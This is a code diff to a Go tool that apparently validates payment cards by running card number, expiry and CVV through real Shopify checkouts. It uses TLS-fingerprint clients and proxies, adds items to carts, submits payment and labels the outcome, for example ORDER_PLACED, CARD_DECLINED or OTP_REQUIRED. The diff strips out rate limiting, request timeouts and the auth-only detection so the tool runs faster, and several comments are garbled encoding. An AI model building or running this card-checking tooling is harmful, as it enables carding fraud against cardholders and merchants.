@@ -286,85 +286,6 @@ var workerSem = make(chan struct{}, maxWorkers)
 // runtime.NumGoroutine() reports thousands of Go runtime goroutines - NOT card checks.
 var activeWorkers atomic.Int64
 
-// domainLastRequest tracks the last time we hit each Shopify domain so we can
-// enforce a minimum gap between same-domain requests (avoids 429 burst storms).
-var (
-        domainMu          sync.Mutex
-        domainLastReq     = make(map[string]time.Time)
-        domainMinGap      = 100 * time.Millisecond
-        domainRateLimited = make(map[string]time.Time) // domain -> reset time
-)
-
-// waitForDomain enforces a minimum gap between requests to the same domain.
-// Call before issuing any HTTP request to a Shopify store.
-func waitForDomain(rawURL string) {
-        host := hostOf(rawURL)
-        if host == "" {
-                return
-        }
-        domainMu.Lock()
-        last := domainLastReq[host]
-        rl, rateLimited := domainRateLimited[host]
-        domainMu.Unlock()
-
-        // If this domain is currently rate-limited, wait until the window resets.
-        if rateLimited && !rl.IsZero() && time.Now().Before(rl) {
-                time.Sleep(time.Until(rl))
-        }
-
-        if !last.IsZero() {
-                if elapsed := time.Since(last); elapsed < domainMinGap {
-                        time.Sleep(domainMinGap - elapsed)
-                }
-        }
-
-        domainMu.Lock()
-        domainLastReq[host] = time.Now()
-        domainMu.Unlock()
-}
-
-// markRateLimited marks a domain as rate-limited for the given duration so
-// subsequent requests to it back off until the window resets.
-func markRateLimited(domain string, d time.Duration) {
-        domainMu.Lock()
-        domainRateLimited[domain] = time.Now().Add(d)
-        domainMu.Unlock()
-}
-
-// hostOf extracts the hostname (host:port) from a raw URL string.
-func hostOf(rawURL string) string {
-        if !strings.HasPrefix(rawURL, "http://") && !strings.HasPrefix(rawURL, "https://") {
-                rawURL = "https://" + rawURL
-        }
-        if u, err := url.Parse(rawURL); err == nil && u.Host != "" {
-                return u.Host
-        }
-        return ""
-}
-
-// authOnlyKeywords lists Shopify response tokens that indicate an
-// authorization-only / verification flow in which NO money was captured.
-// If any appear in the raw response body, the card must NOT be marked Charged.
-var authOnlyKeywords = []string{
-        "AUTHORIZED", "AUTH_ONLY", "AUTH SUCCESS",
-        "3DS_SUCCESS", "3DS_VERIFIED", "3D_SECURE", "3DS_COMPLETE",
-        "VERIFIED", "VERIFICATION_SUCCESS", "VERIFICATION_COMPLETE",
-        "SETUP_INTENT", "SETUP_INTENT_SUCCEEDED",
-        "PAYMENT_AUTHORIZED", "AUTHORIZATION_APPROVED",
-}
-
-// hasAuthOnlyKeyword reports whether the raw Shopify response body contains any
-// auth-only / verification keyword (case-insensitive).
-func hasAuthOnlyKeyword(body string) bool {
-        upper := strings.ToUpper(body)
-        for _, kw := range authOnlyKeywords {
-                if strings.Contains(upper, kw) {
-                        return true
-                }
-        }
-        return false
-}
-
 const (
         // maxWorkers = total goroutine cap across all endpoints.
         // Go goroutines blocked on I/O cost ~2–8 KB stack each.
@@ -572,9 +493,6 @@ func newTLSClient(proxyURL string) (tlsclient.HttpClient, error) {
 func doGQLRequest(client tlsclient.HttpClient, gqlURL string, params map[string]string, headers map[string]string, body map[string]interface{}) (int, string, error) {
         bodyBytes, _ := json.Marshal(body)
 
-        // Enforce a minimum gap between same-domain requests to avoid 429 burst storms.
-        waitForDomain(gqlURL)
-
         buildReq := func() (*fhttp.Request, error) {
                 req, err := fhttp.NewRequest("POST", gqlURL, bytes.NewReader(bodyBytes))
                 if err != nil {
@@ -613,11 +531,6 @@ func doGQLRequest(client tlsclient.HttpClient, gqlURL string, params map[string]
                 if err != nil {
                         return 0, "", err
                 }
-                // Hard per-request timeout so a stalled Shopify/Cloudflare
-                // connection cannot block a worker indefinitely.
-                ctx, cancel := context.WithTimeout(context.Background(), 12*time.Second)
-                defer cancel()
-                req = req.WithContext(ctx)
                 resp, err := client.Do(req)
                 if err != nil {
                         return 0, "", err
@@ -629,13 +542,8 @@ func doGQLRequest(client tlsclient.HttpClient, gqlURL string, params map[string]
 
         sc, txt, err := doOnce()
         if err == nil && (sc == 429 || sc == 503) {
-                domain := hostOf(gqlURL)
-                if sc == 429 {
-                        // Mark the domain rate-limited so other in-flight checks
-                        // to the same store back off until the window resets.
-                        markRateLimited(domain, 10*time.Second)
-                }
-                // Exponential back-off (800–1600 ms jitter) before the single retry.
+                // Jittered back-off: 800–1600 ms. Fixed 1500 ms wastes throughput
+                // on a fast retry that would have succeeded at 800 ms.
                 time.Sleep(time.Duration(800+rand.Intn(800)) * time.Millisecond)
                 sc, txt, err = doOnce()
         }
@@ -647,7 +555,6 @@ func doGQLRequest(client tlsclient.HttpClient, gqlURL string, params map[string]
 // ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚ÂÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚Â¢Ãƒâ€šÃ‚Â
 
 type ProductResult struct {
-        ProductID        string
         Site             string
         Price            string
         VariantID        string
@@ -702,19 +609,14 @@ func fetchProducts(domain, proxyStr string) (*ProductResult, error) {
                 ctx, cancel := context.WithTimeout(context.Background(), 17*time.Second)
                 defer cancel()
                 req = req.WithContext(ctx)
-                // Enforce a minimum gap between same-domain requests.
-                waitForDomain(domain)
                 resp, err := client.Do(req)
                 if err != nil {
                         return nil, err
                 }
                 defer resp.Body.Close()
-                // 429 / 503 → mark domain rate-limited, back off, and retry once
+                // 429 / 503 â†’ wait and retry once
                 if resp.StatusCode == 429 || resp.StatusCode == 503 {
                         io.Copy(io.Discard, resp.Body)
-                        if resp.StatusCode == 429 {
-                                markRateLimited(domain, 10*time.Second)
-                        }
                         // Jittered back-off 600–1400 ms — faster recovery on transient 429.
                         time.Sleep(time.Duration(600+rand.Intn(800)) * time.Millisecond)
                         req2, _ := fhttp.NewRequest("GET", domain+"/products.json?limit=250", nil)
@@ -869,13 +771,6 @@ func fetchProductsPhysical(domain, proxyStr string) (*ProductResult, error) {
                         "accept-language": []string{"en-US,en;q=0.9"},
                         fhttp.HeaderOrderKey: []string{"user-agent", "accept", "accept-language"},
                 }
-                // Enforce a minimum gap between same-domain requests.
-                waitForDomain(domain)
-                // Hard per-request timeout so a stalled Shopify/Cloudflare
-                // connection cannot block a worker indefinitely.
-                ctxPF2, cancelPF2 := context.WithTimeout(context.Background(), 12*time.Second)
-                defer cancelPF2()
-                req2 = req2.WithContext(ctxPF2)
                 resp2, e2 := client2.Do(req2)
                 if e2 != nil {
                         return nil, e2
@@ -1206,10 +1101,6 @@ type CheckResult struct {
         Gateway  string
         Price    string
         Currency string
-        // RawBody carries the last raw Shopify response body for the response so
-        // buildResult can run strict auth-only keyword detection (e.g. AUTHORIZED,
-        // 3DS_SUCCESS, VERIFIED, SETUP_INTENT) before marking a card as Charged.
-        RawBody string
 }
 
 // generatePageID returns a random 16-char hex string used as analytics.pageId.
@@ -1225,14 +1116,14 @@ func generatePageID() string {
 // Matches Python's inline receipt-check + poll pattern used in all retry handlers.
 func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gqlURL string, gqlHeaders map[string]string, sst, gateway, totalPrice, currency string) CheckResult {
         if sr == nil {
-                return CheckResult{false, "nil retry result", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "nil retry result", gateway, totalPrice, currency}
         }
         typeName := fmt.Sprintf("%v", sr["__typename"])
         switch typeName {
         case "SubmitSuccess", "SubmitAlreadyAccepted", "SubmittedForCompletion", "SubmitSuccessWithReceipt":
                 rc := navMap(sr, "receipt")
                 if rc == nil || len(rc) == 0 {
-                        return CheckResult{false, "Submit accepted but no receipt", gateway, totalPrice, currency, ""}
+                        return CheckResult{false, "Submit accepted but no receipt", gateway, totalPrice, currency}
                 }
                 rcType := fmt.Sprintf("%v", rc["__typename"])
                 if rcType == "ProcessedReceipt" {
@@ -1247,11 +1138,11 @@ func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gql
                                         }
                                 }
                         }
-                        return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency, ""}
+                        return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
                 }
                 rid := fmt.Sprintf("%v", rc["id"])
                 if rid == "" || rid == "<nil>" {
-                        return CheckResult{false, "Submit accepted no receipt ID", gateway, totalPrice, currency, ""}
+                        return CheckResult{false, "Submit accepted no receipt ID", gateway, totalPrice, currency}
                 }
                 // Poll for result — mirrors Python's inline poll in retry handlers
                 pollBody := map[string]interface{}{
@@ -1263,7 +1154,7 @@ func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gql
                 for poll := 0; poll < 4; poll++ {
                         _, pt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "PollForReceipt"}, gqlHeaders, pollBody)
                         if isCaptchaRequired(pt) {
-                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
                         }
                         var pj map[string]interface{}
                         if json.Unmarshal([]byte(pt), &pj) != nil {
@@ -1288,7 +1179,7 @@ func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gql
                                                 }
                                         }
                                 }
-                                return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency, ""}
+                                return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
                         case "FailedReceipt":
                                 if pe := navMap(prec, "processingError"); pe != nil {
                                         pet := fmt.Sprintf("%v", pe["__typename"])
@@ -1296,29 +1187,29 @@ func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gql
                                                 code := fmt.Sprintf("%v", pe["code"])
                                                 msg := fmt.Sprintf("%v", pe["messageUntranslated"])
                                                 if (code == "GENERIC_ERROR" || code == "PAYMENT_FAILED" || code == "<nil>" || code == "") && msg != "" && msg != "<nil>" {
-                                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(msg)), gateway, totalPrice, currency, ""}
+                                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(msg)), gateway, totalPrice, currency}
                                                 }
                                                 if code != "" && code != "<nil>" {
-                                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency, ""}
+                                                        return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency}
                                                 }
                                         }
                                         code := fmt.Sprintf("%v", pe["code"])
                                         if code != "" && code != "<nil>" {
-                                                return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency, ""}
+                                                return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency}
                                         }
                                 }
-                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency, ""}
+                                return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
                         case "ActionRequiredReceipt":
-                                return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency, ""}
+                                return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency}
                         case "ProcessingReceipt", "WaitingReceipt":
                                 time.Sleep(1 * time.Second)
                                 continue
                         }
                 }
                 // Poll timeout — text-based fallbacks matching Python
-                return CheckResult{true, "MISMATCHED_BILL", gateway, totalPrice, currency, ""}
+                return CheckResult{true, "MISMATCHED_BILL", gateway, totalPrice, currency}
         case "SubmitFailed":
-                return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", sr["reason"])), gateway, totalPrice, currency, ""}
+                return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", sr["reason"])), gateway, totalPrice, currency}
         case "SubmitRejected":
                 errs := navSlice(sr, "errors")
                 if len(errs) > 0 {
@@ -1326,14 +1217,14 @@ func evalRetrySubmit(sr map[string]interface{}, client tlsclient.HttpClient, gql
                                 code := fmt.Sprintf("%v", em["code"])
                                 lm := fmt.Sprintf("%v", em["localizedMessage"])
                                 if code != "" && code != "<nil>" {
-                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency, ""}
+                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency}
                                 }
-                                return CheckResult{false, sanitizeMsg(extractCleanResponse(lm)), gateway, totalPrice, currency, ""}
+                                return CheckResult{false, sanitizeMsg(extractCleanResponse(lm)), gateway, totalPrice, currency}
                         }
                 }
-                return CheckResult{false, "SubmitRejected on retry", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "SubmitRejected on retry", gateway, totalPrice, currency}
         }
-        return CheckResult{false, "Unexpected retry result: " + typeName, gateway, totalPrice, currency, ""}
+        return CheckResult{false, "Unexpected retry result: " + typeName, gateway, totalPrice, currency}
 }
 
 // processCard is the public entry point — no product override, triedDigital=false.
@@ -1367,7 +1258,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                 client, err = newTLSClient("")
         }
         if err != nil {
-                return CheckResult{false, "TLS client error: " + err.Error(), gateway, totalPrice, currency, ""}
+                return CheckResult{false, "TLS client error: " + err.Error(), gateway, totalPrice, currency}
         }
         deliveryRetried := false
 
@@ -1379,7 +1270,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                 var fetchErr error
                 prod, fetchErr = fetchProducts(ourl, proxyStr)
                 if fetchErr != nil {
-                        return CheckResult{false, fetchErr.Error(), gateway, totalPrice, currency, ""}
+                        return CheckResult{false, fetchErr.Error(), gateway, totalPrice, currency}
                 }
         }
         variantID := prod.VariantID
@@ -1429,13 +1320,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                         // Attempt 1: form-encoded
                         cr, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
                         setCartHeaders(cr, "application/x-www-form-urlencoded")
-                        // Hard per-request timeout so a stalled Shopify/Cloudflare
-                        // connection cannot block a worker indefinitely.
-                        ctxCart, cancelCart := context.WithTimeout(context.Background(), 12*time.Second)
-                        defer cancelCart()
-                        cr = cr.WithContext(ctxCart)
-                        // Enforce a minimum gap between same-domain requests.
-                        waitForDomain(cartURL2)
                         cResp, cErr := c.Do(cr)
                         cStatus := 0
                         if cResp != nil {
@@ -1448,16 +1332,10 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                         }
                         // 429/503 → rate limited, back off with jitter and retry once
                         if cStatus == 429 || cStatus == 503 {
-                                if cStatus == 429 {
-                                        markRateLimited(cartURL2, 10*time.Second)
-                                }
                                 // Jittered back-off 600–1400 ms — faster recovery on transient 429.
-                                time.Sleep(time.Duration(600+rand.Intn(800)) * time.Millisecond)
+                        time.Sleep(time.Duration(600+rand.Intn(800)) * time.Millisecond)
                                 cr3, _ := fhttp.NewRequest("POST", cartURL2, strings.NewReader(fmt.Sprintf("id=%s&quantity=1", vid2)))
                                 setCartHeaders(cr3, "application/x-www-form-urlencoded")
-                                ctxCart3, cancelCart3 := context.WithTimeout(context.Background(), 12*time.Second)
-                                defer cancelCart3()
-                                cr3 = cr3.WithContext(ctxCart3)
                                 r3, e3 := c.Do(cr3)
                                 if r3 != nil {
                                         cStatus = r3.StatusCode
@@ -1477,9 +1355,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                         })
                         cr2, _ := fhttp.NewRequest("POST", cartURL2, bytes.NewReader(jsonCD))
                         setCartHeaders(cr2, "application/json")
-                        ctxCart2, cancelCart2 := context.WithTimeout(context.Background(), 12*time.Second)
-                        defer cancelCart2()
-                        cr2 = cr2.WithContext(ctxCart2)
                         cResp2, cErr2 := c.Do(cr2)
                         if cResp2 != nil {
                                 cStatus = cResp2.StatusCode
@@ -1558,7 +1433,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                 } else if cartStatus > 0 {
                         errMsg = fmt.Sprintf("Cart add HTTP %d", cartStatus)
                 }
-                return CheckResult{false, errMsg, gateway, totalPrice, currency, ""}
+                return CheckResult{false, errMsg, gateway, totalPrice, currency}
         }
 
         // ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ Step 3: open checkout (POST with follow-redirects) ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬ÃƒÆ’Ã‚Â¢ÃƒÂ¢Ã¢â€šÂ¬Ã‚ÂÃƒÂ¢Ã¢â‚¬Å¡Ã‚Â¬
@@ -1605,7 +1480,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                         }
                 }
                 if err != nil {
-                        return CheckResult{false, "Checkout error: " + err.Error(), gateway, totalPrice, currency, ""}
+                        return CheckResult{false, "Checkout error: " + err.Error(), gateway, totalPrice, currency}
                 }
         }
         defer checkoutResp.Body.Close()
